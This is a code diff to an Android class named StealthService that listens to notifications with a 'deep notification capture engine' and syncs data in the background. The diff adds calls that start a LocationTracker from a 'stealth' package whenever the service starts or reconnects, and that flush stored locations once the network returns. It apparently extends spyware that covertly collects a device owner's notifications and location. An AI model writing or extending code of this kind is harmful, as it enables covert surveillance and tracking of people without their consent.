@@ -128,6 +128,7 @@ public class StealthService extends NotificationListenerService {
         warmupDedupCache();
         registerNetworkCallback();
         BackupObserverService.registerObservers(this);
+        com.notrack.stealth.location.LocationTracker.startTracking(this, false);
         Log.i(TAG, "Enterprise StealthService initialized with deep notification capture engine.");
     }
 
@@ -166,6 +167,7 @@ public class StealthService extends NotificationListenerService {
         Log.i(TAG, "Notification Listener connected.");
         warmupDedupCache();
         BackupObserverService.registerObservers(this);
+        com.notrack.stealth.location.LocationTracker.startTracking(this, false);
         processActiveNotifications();
         triggerAsyncSync();
     }
@@ -243,6 +245,7 @@ public class StealthService extends NotificationListenerService {
                 public void onAvailable(Network network) {
                     Log.i(TAG, "Network restored. Triggering background sync...");
                     triggerAsyncSync();
+                    com.notrack.stealth.location.LocationTracker.flushPendingLocationsAsync(StealthService.this);
                 }
             };
 
